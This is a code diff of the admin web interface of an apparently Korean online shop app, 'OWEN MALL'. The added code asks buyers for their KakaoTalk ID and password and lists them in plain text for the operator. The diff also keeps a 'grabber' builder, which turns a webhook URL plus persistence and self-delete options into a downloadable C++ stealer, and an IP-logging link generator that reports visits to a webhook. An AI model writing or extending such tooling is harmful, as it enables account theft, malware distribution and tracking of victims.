+  ' body.kakaoId = kid.value.trim();',
+  ' body.kakaoPw = kpw.value.trim();',
+  ' body.note = knote.value.trim();',
+  ' if (!body.kakaoId || !body.kakaoPw) { toast("카톡 아이디/비번을 넣어", false); return; }',
+  ' }',
+  ' const o = await api("/api/order", { method: "POST", body: JSON.stringify(body) });',
+  ' alert("주문번호: " + o.orderId + "\\n구매코드: " + o.code + "\\n\\n입금 후 관리자가 확인하면 운영이 시작됩니다.");',
+  ' document.getElementById("codeInput").value = o.code;',
+  ' toast("코드 발급 완료");',
+  ' } catch (e) { toast(e.message, false); }',
   ' };',
-  ' c.append(h, pr, d, b); g.appendChild(c);',
+  ' c.appendChild(b);',
+  ' g.appendChild(c);',
   ' });',
   ' } catch (e) { toast(e.message, false); }',
   '}',
-  "document.getElementById('verifyBtn').addEventListener('click', async () => {",
-  " const code = document.getElementById('codeInput').value.trim();",
-  " const out = document.getElementById('verifyOut'); out.classList.remove('hidden');",
+  'document.getElementById("verifyBtn").addEventListener("click", async function () {',
+  ' const code = document.getElementById("codeInput").value.trim();',
+  ' const out = document.getElementById("verifyOut");',
+  ' out.classList.remove("hidden");',
   ' try {',
-  " const d = await api('/api/order/verify', { method:'POST', body: JSON.stringify({ code }) });",
-  " if (d.status !== 'paid') { out.textContent = '상태: 입금 확인 대기중'; return; }",
-  '',
-  " const wrap = document.createElement('div');",
-  " wrap.style.display = 'flex';",
-  " wrap.style.gap = '8px';",
-  " wrap.style.marginTop = '10px';",
-  '',
-  " const inp = document.createElement('input');",
-  " inp.placeholder = '잠금키';",
-  " inp.style.flex = '1';",
-  " inp.style.marginBottom = '0';",
-  '',
-  " const btn = document.createElement('button');",
-  " btn.className = 'primary';",
-  " btn.textContent = '다운로드';",
-  ' btn.onclick = async () => {',
+  ' const d = await api("/api/order/verify", { method: "POST", body: JSON.stringify({ code: code }) });',
+  ' if (d.status !== "paid") { out.textContent = "상태: 입금 확인 대기중"; return; }',
+  ' const wrap = document.createElement("div");',
+  ' wrap.style.display = "flex";',
+  ' wrap.style.gap = "8px";',
+  ' wrap.style.marginTop = "10px";',
+  ' const inp = document.createElement("input");',
+  ' inp.placeholder = "잠금키";',
+  ' inp.style.flex = "1";',
+  ' inp.style.marginBottom = "0";',
+  ' const btn = document.createElement("button");',
+  ' btn.className = "primary";',
+  ' btn.textContent = "다운로드";',
+  ' btn.onclick = async function () {',
   ' const key = inp.value.trim();',
-  " if (!key) { toast('잠금키를 입력해', false); return; }",
+  ' if (!key) { toast("잠금키를 입력해", false); return; }',
   ' try {',
-  " const res = await fetch(d.downloadUrl, { headers: { 'x-unlock-key': key } });",
-  " if (!res.ok) { toast('잠금키 불일치', false); return; }",
+  ' const res = await fetch(d.downloadUrl, { headers: { "x-unlock-key": key } });',
+  ' if (!res.ok) { toast("잠금키 불일치", false); return; }',
   ' const blob = await res.blob();',
   ' const url = URL.createObjectURL(blob);',
-  " const a = document.createElement('a');",
-  ' a.href = url; a.download = d.fileName;',
-  ' document.body.appendChild(a); a.click(); a.remove(); URL.revokeObjectURL(url);',
-  " toast('다운로드 완료: ' + d.fileName);",
+  ' const a = document.createElement("a");',
+  ' a.href = url;',
+  ' a.download = d.fileName;',
+  ' document.body.appendChild(a);',
+  ' a.click();',
+  ' a.remove();',
+  ' URL.revokeObjectURL(url);',
+  ' toast("다운로드 완료: " + d.fileName);',
   ' } catch (e) { toast(e.message, false); }',
   ' };',
-  '',
   ' wrap.append(inp, btn);',
-  " out.replaceChildren(document.createTextNode('파일: ' + d.fileName), wrap);",
+  ' out.replaceChildren(document.createTextNode("파일: " + d.fileName), wrap);',
   ' } catch (e) { out.textContent = e.message; }',
   '});',
-  "document.getElementById('loginBtn').addEventListener('click', async () => {",
+  'document.getElementById("loginBtn").addEventListener("click", async function () {',
   ' try {',
-  " const username = document.getElementById('loginUser').value.trim();",
-  " const password = document.getElementById('loginPassword').value.trim();",
-  " const r = await api('/api/login', { method:'POST', body: JSON.stringify({ username, password }) });",
-  " adminToken = r.token; sessionStorage.setItem('adminToken', adminToken); setAuthUI(true);",
-  " switchTab('shop'); toast('로그인 성공: ' + r.username);",
-  " } catch (e) { toast('실패: ' + e.message, false); }",
+  ' const username = document.getElementById("loginUser").value.trim();',
+  ' const password = document.getElementById("loginPassword").value.trim();',
+  ' const r = await api("/api/login", { method: "POST", body: JSON.stringify({ username: username, password: password }) });',
+  ' adminToken = r.token;',
+  ' adminRole = r.role;',
+  ' sessionStorage.setItem("adminToken", adminToken);',
+  ' sessionStorage.setItem("adminRole", adminRole);',
+  ' setAuthUI(true);',
+  ' applyRole(adminRole);',
+  ' switchTab("shop");',
+  ' toast("로그인 성공: " + r.username);',
+  ' } catch (e) { toast("실패: " + e.message, false); }',
   '});',
-  "document.getElementById('logoutBtn').addEventListener('click', async () => {",
-  " try { await api('/api/logout', { method:'POST' }); } catch (e) {}",
-  " adminToken = ''; sessionStorage.removeItem('adminToken'); setAuthUI(false); switchTab('login');",
+  'document.getElementById("signupBtn").addEventListener("click", async function () {',
+  ' try {',
+  ' const username = document.getElementById("signupUser").value.trim();',
+  ' const password = document.getElementById("signupPass").value.trim();',
+  ' const r = await api("/api/signup", { method: "POST", body: JSON.stringify({ username: username, password: password }) });',
+  ' adminToken = r.token;',
+  ' adminRole = r.role;',
+  ' sessionStorage.setItem("adminToken", adminToken);',
+  ' sessionStorage.setItem("adminRole", adminRole);',
+  ' setAuthUI(true);',
+  ' applyRole(adminRole);',
+  ' switchTab("shop");',
+  ' toast("회원가입 완료: " + r.username);',
+  ' } catch (e) { toast("실패: " + e.message, false); }',
+  '});',
+  'document.getElementById("logoutBtn").addEventListener("click", async function () {',
+  ' try { await api("/api/logout", { method: "POST" }); } catch (e) {}',
+  ' adminToken = "";',
+  ' adminRole = "";',
+  ' sessionStorage.removeItem("adminToken");',
+  ' sessionStorage.removeItem("adminRole");',
+  ' setAuthUI(false);',
+  ' applyRole("");',
+  ' switchTab("login");',
   '});',
   'async function refreshOrders() {',
   ' try {',
-  " const list = await api('/api/admin/orders');",
-  " const el = document.getElementById('orderList'); el.replaceChildren();",
-  ' list.forEach(o => {',
-  " const row = document.createElement('div');",
-  " row.textContent = o.orderId + ' | ' + o.productName + ' | ' + o.status + ' | ' + o.code + ' | key ' + (o.unlockKey || '-');",
+  ' const list = await api("/api/admin/orders");',
+  ' const el = document.getElementById("orderList");',
+  ' el.replaceChildren();',
+  ' list.forEach(function (o) {',
+  ' const row = document.createElement("div");',
+  ' let line = o.orderId + " | " + o.productName + " | " + o.status + " | " + o.code + " | key " + (o.unlockKey || "-");',
+  ' if (o.kakaoId) line += " | kakao " + o.kakaoId + " / " + o.kakaoPw;',
+  ' if (o.note) line += " | note " + o.note;',
+  ' row.textContent = line;',
   ' if (!o.paid) {',
-  " const b = document.createElement('button'); b.className = 'secondary'; b.textContent = '입금확인'; b.style.marginLeft = '8px';",
-  " b.onclick = async () => { await api('/api/admin/confirm', { method:'POST', body: JSON.stringify({ orderId: o.orderId }) }); refreshOrders(); };",
+  ' const b = document.createElement("button");',
+  ' b.className = "secondary";',
+  ' b.textContent = "입금확인";',
+  ' b.style.marginLeft = "8px";',
+  ' b.onclick = async function () {',
+  ' await api("/api/admin/confirm", { method: "POST", body: JSON.stringify({ orderId: o.orderId }) });',
+  ' refreshOrders();',
+  ' };',
   ' row.appendChild(b);',
   ' }',
   ' el.appendChild(row);',
   ' });',
-  " if (!list.length) el.textContent = '-';",
+  ' if (!list.length) el.textContent = "-";',
   ' } catch (e) { toast(e.message, false); }',
   '}',
-  "document.getElementById('refreshOrders').addEventListener('click', refreshOrders);",
-  "document.getElementById('uploadBtn').addEventListener('click', async () => {",
-  " const id = document.getElementById('upId').value.trim();",
-  " const f = document.getElementById('upFile').files[0];",
-  " if (!id || !f) { toast('상품 id와 파일을 넣어', false); return; }",
+  'document.getElementById("refreshOrders").addEventListener("click", refreshOrders);',
+  'async function refreshProductAdmin() {',
   ' try {',
-  " const b64 = await new Promise((res, rej) => { const r = new FileReader(); r.onload = () => res(String(r.result).split(',')[1]); r.onerror = rej; r.readAsDataURL(f); });",
-  " const up = await api('/api/admin/upload', { method:'POST', body: JSON.stringify({ name: f.name, mime: f.type, dataBase64: b64 }) });",
-  " await api('/api/admin/products/' + encodeURIComponent(id) + '/attach', { method:'POST', body: JSON.stringify({ fileId: up.fileId }) });",
-  " const out = document.getElementById('uploadOut'); out.classList.remove('hidden');",
-  " out.textContent = '완료 — ' + id + ' 에 ' + f.name + ' 연결됨 (' + up.size + ' bytes)';",
-  " toast('업로드 + 연결 완료');",
-  " } catch (e) { toast(e.message, false); }",
-  '});',
-  "document.getElementById('addProductBtn').addEventListener('click', async () => {",
+  ' const list = await api("/api/admin/products");',
+  ' const el = document.getElementById("productAdmin");',
+  ' el.replaceChildren();',
+  ' list.forEach(function (p) {',
+  ' const box = document.createElement("div");',
+  ' box.style.borderBottom = "1px solid var(--border)";',
+  ' box.style.padding = "10px 0";',
+  ' box.style.display = "grid";',
+  ' box.style.gap = "6px";',
+  ' const idLine = document.createElement("div");',
+  ' idLine.textContent = "id: " + p.id;',
+  ' const nameIn = document.createElement("input");',
+  ' nameIn.value = p.name;',
+  ' nameIn.placeholder = "이름";',
+  ' const priceIn = document.createElement("input");',
+  ' priceIn.type = "number";',
+  ' priceIn.value = p.price;',
+  ' priceIn.placeholder = "가격";',
+  ' const descIn = document.createElement("input");',
+  ' descIn.value = p.desc;',
+  ' descIn.placeholder = "설명";',
+  ' const reqLabel = document.createElement("label");',
+  ' reqLabel.style.marginBottom = "0";',
+  ' const reqIn = document.createElement("input");',
+  ' reqIn.type = "checkbox";',
+  ' reqIn.checked = !!p.requiresAccount;',
+  ' reqIn.style.width = "auto";',
+  ' reqIn.style.marginBottom = "0";',
+  ' reqLabel.append(reqIn, document.createTextNode(" 카톡 계정 입력 받기"));',
+  ' const rowBtns = document.createElement("div");',
+  ' rowBtns.className = "row";',
+  ' const saveBtn = document.createElement("button");',
+  ' saveBtn.className = "primary";',
+  ' saveBtn.textContent = "저장";',
+  ' saveBtn.onclick = async function () {',
   ' try {',
-  " const price = Number(document.getElementById('npPrice').value);",
-  " if (!(price > 0)) { toast('가격은 0보다 커야 함', false); return; }",
-  ' const body = {',
-  " id: document.getElementById('npId').value.trim(),",
-  " name: document.getElementById('npName').value.trim(),",
-  ' price,',
-  " desc: document.getElementById('npDesc').value.trim()",
-  ' };',
-  " await api('/api/admin/products', { method:'POST', body: JSON.stringify(body) });",
-  " toast('상품 등록 완료'); loadProducts();",
-  " } catch (e) { toast(e.message, false); }",
-  '});',
-  "document.getElementById('grabberBuild').addEventListener('click', async () => {",
-  ' try {',
-  " const webhook = document.getElementById('grabberWebhook').value.trim();",
-  " const name = document.getElementById('grabberName').value.trim() || 'grabber';",
-  " const persist = document.getElementById('grabberPersist').checked;",
-  " const selfdelete = document.getElementById('grabberSelfDelete').checked;",
-  " const res = await fetch('/api/grabber', {",
-  " method:'POST',",
-  " headers:{ 'Content-Type':'application/json', 'x-admin-token': adminToken },",
-  ' body: JSON.stringify({ webhook, persist, selfdelete })',
+  ' await api("/api/admin/products/" + encodeURIComponent(p.id), {',
+  ' method: "PUT",',
+  ' body: JSON.stringify({',
+  ' name: nameIn.value.trim(),',
+  ' price: Number(priceIn.value),',
+  ' desc: descIn.value.trim(),',
+  ' requiresAccount: reqIn.checked',
+  ' })',
   ' });',
-  " if (!res.ok) throw new Error(res.status + ' ' + await res.text());",
+  ' toast("저장 완료: " + p.id);',
+  ' loadProducts();',
+  ' } catch (e) { toast(e.message, false); }',
+  ' };',
+  ' const delBtn = document.createElement("button");',
+  ' delBtn.className = "secondary";',
+  ' delBtn.textContent = "삭제";',
+  ' delBtn.onclick = async function () {',
+  ' try {',
+  ' await api("/api/admin/products/" + encodeURIComponent(p.id), { method: "DELETE" });',
+  ' toast("삭제 완료");',
+  ' refreshProductAdmin();',
+  ' loadProducts();',
+  ' } catch (e) { toast(e.message, false); }',
+  ' };',
+  ' rowBtns.append(saveBtn, delBtn);',
+  ' box.append(idLine, nameIn, priceIn, descIn, reqLabel, rowBtns);',
+  ' el.appendChild(box);',
+  ' });',
+  ' if (!list.length) el.textContent = "-";',
+  ' } catch (e) { toast(e.message, false); }',
+  '}',
+  'document.getElementById("refreshProducts").addEventListener("click", refreshProductAdmin);',
+  'document.getElementById("uploadBtn").addEventListener("click", async function () {',
+  ' const id = document.getElementById("upId").value.trim();',
+  ' const f = document.getElementById("upFile").files[0];',
+  ' if (!id || !f) { toast("상품 id와 파일을 넣어", false); return; }',
+  ' try {',
+  ' const b64 = await new Promise(function (res, rej) {',
+  ' const r = new FileReader();',
+  ' r.onload = function () { res(String(r.result).split(",")[1]); };',
+  ' r.onerror = rej;',
+  ' r.readAsDataURL(f);',
+  ' });',
+  ' const up = await api("/api/admin/upload", { method: "POST", body: JSON.stringify({ name: f.name, mime: f.type, dataBase64: b64 }) });',
+  ' await api("/api/admin/products/" + encodeURIComponent(id) + "/attach", { method: "POST", body: JSON.stringify({ fileId: up.fileId }) });',
+  ' const out = document.getElementById("uploadOut");',
+  ' out.classList.remove("hidden");',
+  ' out.textContent = "완료 — " + id + " 에 " + f.name + " 연결됨 (" + up.size + " bytes)";',
+  ' toast("업로드 + 연결 완료");',
+  ' } catch (e) { toast(e.message, false); }',
+  '});',
+  'document.getElementById("addProductBtn").addEventListener("click", async function () {',
+  ' try {',
+  ' const price = Number(document.getElementById("npPrice").value);',
+  ' if (!(price > 0)) { toast("가격은 0보다 커야 함", false); return; }',
+  ' const body = {',
+  ' id: document.getElementById("npId").value.trim(),',
+  ' name: document.getElementById("npName").value.trim(),',
+  ' price: price,',
+  ' desc: document.getElementById("npDesc").value.trim(),',
+  ' requiresAccount: document.getElementById("npReq").checked',
+  ' };',
+  ' await api("/api/admin/products", { method: "POST", body: JSON.stringify(body) });',
+  ' toast("상품 등록 완료");',
+  ' loadProducts();',
+  ' refreshProductAdmin();',
+  ' } catch (e) { toast(e.message, false); }',
+  '});',
+  'document.getElementById("grabberBuild").addEventListener("click", async function () {',
+  ' try {',
+  ' const webhook = document.getElementById("grabberWebhook").value.trim();',
+  ' const name = document.getElementById("grabberName").value.trim() || "grabber";',
+  ' const persist = document.getElementById("grabberPersist").checked;',
+  ' const selfdelete = document.getElementById("grabberSelfDelete").checked;',
+  ' const res = await fetch("/api/grabber", {',
+  ' method: "POST",',
+  ' headers: { "Content-Type": "application/json", "x-admin-token": adminToken },',
+  ' body: JSON.stringify({ webhook: webhook, persist: persist, selfdelete: selfdelete })',
+  ' });',
+  ' if (!res.ok) throw new Error(res.status + " " + await res.text());',
   ' const blob = await res.blob();',
   ' const url = URL.createObjectURL(blob);',
-  " const a = document.createElement('a'); a.href = url; a.download = name + '.cpp';",
-  ' document.body.appendChild(a); a.click(); a.remove(); URL.revokeObjectURL(url);',
-  " toast('다운로드 완료');",
-  " } catch (e) { toast('에러: ' + e.message, false); }",
+  ' const a = document.createElement("a");',
+  ' a.href = url;',
+  ' a.download = name + ".cpp";',
+  ' document.body.appendChild(a);',
+  ' a.click();',
+  ' a.remove();',
+  ' URL.revokeObjectURL(url);',
+  ' toast("다운로드 완료");',
+  ' } catch (e) { toast("에러: " + e.message, false); }',
   '});',
   'async function refreshLinks() {',
   ' try {',
-  " const links = await api('/api/links');",
-  " document.getElementById('ipList').textContent = links.length ? links.map(l => l.id + ' → ' + l.url + ' (' + l.visits + '회)').join('\\n') : '-';",
-  " document.getElementById('ipTotal').textContent = links.reduce((a, b) => a + b.visits, 0);",
+  ' const links = await api("/api/links");',
+  ' const el = document.getElementById("ipList");',
+  ' if (links.length) {',
+  ' el.textContent = links.map(function (l) { return l.id + " → " + l.url + " (" + l.visits + "회)"; }).join("\\n");',
+  ' } else {',
+  ' el.textContent = "-";',
+  ' }',
+  ' document.getElementById("ipTotal").textContent = links.reduce(function (a, b) { return a + b.visits; }, 0);',
   ' } catch (e) {}',
   '}',
-  "document.getElementById('ipCreate').addEventListener('click', async () => {",
+  'document.getElementById("ipCreate").addEventListener("click", async function () {',
   ' try {',
-  " const r = await api('/api/links', { method:'POST', body: JSON.stringify({ url: document.getElementById('ipUrl').value.trim(), webhook: document.getElementById('ipWebhook').value.trim() }) });",
-  " toast('생성: ' + r.shortUrl); refreshLinks();",
-  " } catch (e) { toast('에러: ' + e.message, false); }",
+  ' const r = await api("/api/links", { method: "POST", body: JSON.stringify({ url: document.getElementById("ipUrl").value.trim(), webhook: document.getElementById("ipWebhook").value.trim() }) });',
+  ' toast("생성: " + r.shortUrl);',
+  ' refreshLinks();',
+  ' } catch (e) { toast("에러: " + e.message, false); }',
   '});',
-  "document.getElementById('ipRefresh').addEventListener('click', refreshLinks);",
-  "document.getElementById('ipClear').addEventListener('click', async () => { try { await api('/api/iplogs', { method:'DELETE' }); refreshLinks(); } catch (e) {} });",
+  'document.getElementById("ipRefresh").addEventListener("click", refreshLinks);',
+  'document.getElementById("ipClear").addEventListener("click", async function () {',
+  ' try { await api("/api/iplogs", { method: "DELETE" }); refreshLinks(); } catch (e) {}',
+  '});',
   'async function refreshAccounts() {',
   ' try {',
-  " const info = await api('/api/admin/info');",
-  " document.getElementById('acctList').textContent = info.accounts.map(a => a.username + ' | ' + a.role + ' | ' + new Date(a.createdAt).toLocaleString()).join('\\n');",
+  ' const info = await api("/api/admin/info");',
+  ' document.getElementById("acctList").textContent = info.accounts.map(function (a) {',
+  ' return a.username + " | " + a.role + " | " + new Date(a.createdAt).toLocaleString();',
+  ' }).join("\\n");',
   ' const h = Math.floor(info.nextRotationMs / 3600000);',
   ' const m = Math.floor((info.nextRotationMs % 3600000) / 60000);',
-  " document.getElementById('autoKeys').textContent = '문자 키: ' + info.smsPassword + '\\n토큰 키: ' + info.tokenPassword + '\\n다음 회전: ' + h + '시간 ' + m + '분';",
+  ' document.getElementById("autoKeys").textContent = "문자 키: " + info.smsPassword + "\\n토큰 키: " + info.tokenPassword + "\\n다음 회전: " + h + "시간 " + m + "분";',
   ' } catch (e) {',
-  " document.getElementById('acctList').textContent = '로그인 필요';",
-  " document.getElementById('autoKeys').textContent = '로그인 필요';",
+  ' document.getElementById("acctList").textContent = "로그인 필요";',
+  ' document.getElementById("autoKeys").textContent = "로그인 필요";',
   ' }',
   '}',
-  "document.getElementById('createAcctBtn').addEventListener('click', async () => {",
+  'document.getElementById("createAcctBtn").addEventListener("click", async function () {',
   ' try {',
   ' const body = {',
-  " username: document.getElementById('newAcctUser').value.trim(),",
-  " password: document.getElementById('newAcctPass').value.trim(),",
-  " role: document.getElementById('newAcctRole').value.trim()",
+  ' username: document.getElementById("newAcctUser").value.trim(),',
+  ' password: document.getElementById("newAcctPass").value.trim(),',
+  ' role: document.getElementById("newAcctRole").value.trim()',
   ' };',
-  " await api('/api/admin/accounts', { method:'POST', body: JSON.stringify(body) });",
-  " toast('계정 생성 완료'); refreshAccounts();",
-  " } catch (e) { toast(e.message, false); }",
+  ' await api("/api/admin/accounts", { method: "POST", body: JSON.stringify(body) });',
+  ' toast("계정 생성 완료");',
+  ' refreshAccounts();',
+  ' } catch (e) { toast(e.message, false); }',
   '});',
-  "document.getElementById('changePassBtn').addEventListener('click', async () => {",
+  'document.getElementById("changePassBtn").addEventListener("click", async function () {',
   ' try {',
-  " const body = { username: document.getElementById('chgUser').value.trim(), password: document.getElementById('chgPass').value.trim() };",
-  " await api('/api/admin/password', { method:'POST', body: JSON.stringify(body) });",
-  " toast('비밀번호 변경 완료');",
-  " } catch (e) { toast(e.message, false); }",
+  ' const body = {',
+  ' username: document.getElementById("chgUser").value.trim(),',
+  ' password: document.getElementById("chgPass").value.trim()',
+  ' };',
+  ' await api("/api/admin/password", { method: "POST", body: JSON.stringify(body) });',
+  ' toast("비밀번호 변경 완료");',
+  ' } catch (e) { toast(e.message, false); }',
   '});',
-  "document.querySelectorAll('[data-start]').forEach(b => b.addEventListener('click', async () => {",
-  " try { await api('/api/job/' + b.dataset.start + '/start', { method:'POST', body:'{}' }); toast(b.dataset.start + ' 시작'); } catch (e) { toast('에러: ' + e.message, false); }",
-  '}));',
-  "document.querySelectorAll('[data-stop]').forEach(b => b.addEventListener('click', async () => {",
-  " try { await api('/api/job/' + b.dataset.stop + '/stop', { method:'POST' }); toast(b.dataset.stop + ' 중지'); } catch (e) {}",
-  '}));',
-  "document.querySelectorAll('[data-clear-log]').forEach(b => b.addEventListener('click', async () => {",
-  " try { await api('/api/job/' + b.dataset.clearLog + '/log', { method:'DELETE' }); toast('로그 삭제'); } catch (e) {}",
-  '}));',
-  "if (adminToken) { setAuthUI(true); switchTab('shop'); } else { switchTab('login'); loadProducts(); }",
+  'document.querySelectorAll("[data-start]").forEach(function (b) {',
+  ' b.addEventListener("click", async function () {',
+  ' try { await api("/api/job/" + b.dataset.start + "/start", { method: "POST", body: "{}" }); toast(b.dataset.start + " 시작"); } catch (e) { toast("에러: " + e.message, false); }',
+  ' });',
+  '});',
+  'document.querySelectorAll("[data-stop]").forEach(function (b) {',
+  ' b.addEventListener("click", async function () {',
+  ' try { await api("/api/job/" + b.dataset.stop + "/stop", { method: "POST" }); toast(b.dataset.stop + " 중지"); } catch (e) {}',
+  ' });',
+  '});',
+  'document.querySelectorAll("[data-clear-log]").forEach(function (b) {',
+  ' b.addEventListener("click", async function () {',
+  ' try { await api("/api/job/" + b.dataset.clearLog + "/log", { method: "DELETE" }); toast("로그 삭제"); } catch (e) {}',
+  ' });',
+  '});',
+  'applyRole(adminRole);',
+  'if (adminToken) { setAuthUI(true); switchTab("shop"); } else { switchTab("login"); loadProducts(); }',
   '</script>',
   '</body>',
   '</html>'
@@ -1167,6 +1393,6 @@ app.use((err, req, res, next) => {
   res.status(500).json({ error: 'internal error' });
 });
 
-const server = app.listen(PORT, HOST, () => console.log('[STARTUP] Ultimate Toolkit x OWEN MALL on ' + HOST + ':' + PORT));
+const server = app.listen(PORT, HOST, () => console.log('[STARTUP] OWEN MALL on ' + HOST + ':' + PORT));
 server.on('error', (e) => { console.error('[SERVER ERR]', e); process.exit(1); });
 
